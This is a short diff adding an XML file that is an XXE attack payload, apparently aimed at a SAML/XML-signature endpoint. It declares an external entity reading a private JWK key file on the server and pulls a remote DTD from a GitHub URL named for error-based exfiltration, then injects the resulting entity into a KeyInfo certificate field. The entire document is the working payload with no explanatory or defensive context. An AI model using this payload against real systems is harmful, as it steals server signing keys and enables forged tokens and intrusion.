@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+  <!ENTITY % dtd SYSTEM "https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/exfil_error.dtd">
+  %dtd;
+]>
+<ds:KeyInfo xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
+  <ds:X509Data><ds:X509Certificate>&exfil;</ds:X509Certificate></ds:X509Data>
+</ds:KeyInfo>
